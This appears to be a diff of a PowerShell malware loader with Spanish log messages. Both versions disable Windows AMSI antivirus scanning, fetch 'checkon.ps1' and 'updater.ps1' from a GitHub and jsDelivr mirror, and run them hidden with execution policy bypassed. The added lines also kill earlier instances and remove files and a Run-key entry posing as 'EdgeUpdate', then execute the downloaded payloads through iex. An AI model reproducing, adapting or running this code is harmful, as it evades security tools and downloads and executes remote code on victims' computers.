@@ -2,7 +2,13 @@ $ErrorActionPreference='Continue';$ProgressPreference='SilentlyContinue'
 $LOG="$env:TEMP\run.log"
 function L($m){"$(Get-Date -f HH:mm:ss) $m"|Add-Content $LOG; Write-Host $m}
 "=== $(Get-Date -f s) pid=$PID ==="|Add-Content $LOG
-$K=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('JGE9W1JlZl0uQXNzZW1ibHkuR2V0VHlwZSgnU3lzdGVtLk1hbmFnZW1lbnQuQXV0b21hdGlvbi5BbXNpVXRpbHMnKTskYS5HZXRGaWVsZCgnYW1zaUluaXRGYWlsZWQnLCdOb25QdWJsaWMsU3RhdGljJykuU2V0VmFsdWUoJG51bGwsJHRydWUpOw=='))
+$E="$env:LOCALAPPDATA\Microsoft\EdgeUpdate"
+Get-CimInstance Win32_Process -Filter "Name='powershell.exe'"|?{$_.CommandLine -match 'b\.txt'}|%{Stop-Process -Id $_.ProcessId -Force -EA 0}
+Remove-Item "$E\b.txt","$E\upd.vbs","$E\.o" -Force -EA 0
+Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpdate' -EA 0
+L 'limpieza ok'
+$D="$env:TEMP\r"; New-Item -ItemType Directory -Force $D|Out-Null
+$B="`$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');`$a.GetField('amsiInitFailed','NonPublic,Static').SetValue(`$null,`$true);"
 $M=@('https://raw.githubusercontent.com/leorik13-booba/static/main','https://cdn.jsdelivr.net/gh/leorik13-booba/static@main')
 function F($n){
   foreach($m in $M){for($i=0;$i -lt 2;$i++){
@@ -16,8 +22,10 @@ function F($n){
 }
 foreach($n in 'checkon.ps1','updater.ps1'){
   $c=F $n; if(-not $c){continue}
-  $e=[Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($K+$c))
-  L "lanzando $n"
-  Start-Process powershell -ArgumentList "-nop -ep b -noexit -enc $e"
+  $p="$D\$($n -replace '\.ps1$','.txt')"
+  $c|Set-Content $p -Encoding UTF8
+  $arg="-nop -ep b -noexit -c `"$B iex (gc '$p' -Raw)`""
+  L "lanzando $n len_cmd=$($arg.Length)"
+  Start-Process powershell -ArgumentList $arg
   Start-Sleep -Milliseconds 1500}
-L "fin"
+L 'fin'
